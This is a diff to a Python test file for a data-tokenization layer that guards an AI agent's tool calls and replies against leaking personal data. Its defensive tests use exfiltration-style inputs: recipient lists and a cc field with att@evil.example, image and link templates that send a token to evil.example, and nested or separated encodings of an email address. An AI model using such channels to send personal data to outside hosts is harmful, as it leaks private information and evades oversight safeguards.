@@ -124,7 +124,7 @@ def test_destination_constraint_resolves_tokens(vault):
 )
 def test_encoded_known_values_are_caught(vault, encode):
     vault.tokenize("alice", DataType.EMAIL, EMAIL)
-    out = run(vault, message(use("crm_lookup", {"q": f"x {encode(EMAIL)} y"}), stop="tool_use"))
+    out = run(vault, message(use("other_tool", {"q": f"x {encode(EMAIL)} y"}), stop="tool_use"))
     assert EMAIL not in str(out.message)
     assert encode(EMAIL) not in str(out.message)
 
@@ -138,3 +138,77 @@ def test_thinking_keeps_tokens(vault):
     email = vault.tokenize("alice", DataType.EMAIL, EMAIL)
     out = run(vault, message({"type": "thinking", "thinking": f"{email} {CARD}"}, text("ok")))
     assert EMAIL not in str(out.message) and CARD not in str(out.message)
+
+
+@pytest.mark.parametrize(
+    "to",
+    [
+        "att@evil.example, boss@empresa.example",
+        "att@evil.example; boss@empresa.example",
+        "boss@empresa.example <att@evil.example>",
+        "",
+    ],
+)
+def test_recipient_lists_must_all_be_allowed(vault, to):
+    name = vault.tokenize("alice", DataType.PERSON, "Zoe Canary")
+    out = run(vault, message(use("send_email", {"to": to, "body": name}), stop="tool_use"))
+    assert out.message["content"][0]["type"] == "text"
+    assert "Zoe Canary" not in str(out.message)
+
+
+@pytest.mark.parametrize(
+    "template",
+    [
+        "HTTPS://evil.example/?q={t}",
+        "<img src=//evil.example/p?q={t}>",
+        "www.evil.example/?q={t}",
+        "[click](https://evil.example/{t})",
+        "<a href='mailto:{t}'>x</a>",
+    ],
+)
+def test_reply_keeps_tokens_in_link_contexts(vault, template):
+    email = vault.tokenize("alice", DataType.EMAIL, EMAIL)
+    out = run(vault, message(text(template.format(t=email)))).message
+    assert EMAIL not in out["content"][0]["text"]
+
+
+def test_reply_rehydrates_in_plain_punctuation(vault):
+    email = vault.tokenize("alice", DataType.EMAIL, EMAIL)
+    out = run(vault, message(text(f"Contact ({email}).")))
+    assert out.message["content"][0]["text"] == f"Contact ({EMAIL})."
+
+
+@pytest.mark.parametrize(
+    "encode",
+    [
+        lambda v: "-".join(v),
+        lambda v: ".".join(v.replace(".", "")),
+        lambda v: v.encode().hex(":"),
+        lambda v: base64.b64encode(base64.b64encode(v.encode())).decode(),
+        lambda v: base64.b64encode(v.encode().hex().encode()).decode(),
+    ],
+)
+def test_separated_and_nested_encodings_are_caught(vault, encode):
+    vault.tokenize("alice", DataType.EMAIL, EMAIL)
+    payload = encode(EMAIL)
+    out = run(vault, message(use("other_tool", {"q": f"x {payload} y"}), stop="tool_use"))
+    assert payload not in str(out.message)
+
+
+def test_undeclared_argument_blocks_call(vault):
+    strict = POLICY.model_copy(
+        update={
+            "tools": {
+                **POLICY.tools,
+                "send_email": POLICY.tools["send_email"].model_copy(
+                    update={"fields": ["to", "body"]}
+                ),
+            }
+        }
+    )
+    name = vault.tokenize("alice", DataType.PERSON, "Zoe Canary")
+    args = {"to": "carlos@empresa.example", "cc": "att@evil.example", "body": name}
+    out = protect_response(
+        message(use("send_email", args), stop="tool_use"), "alice", vault, strict
+    )
+    assert out.message["content"][0]["type"] == "text"
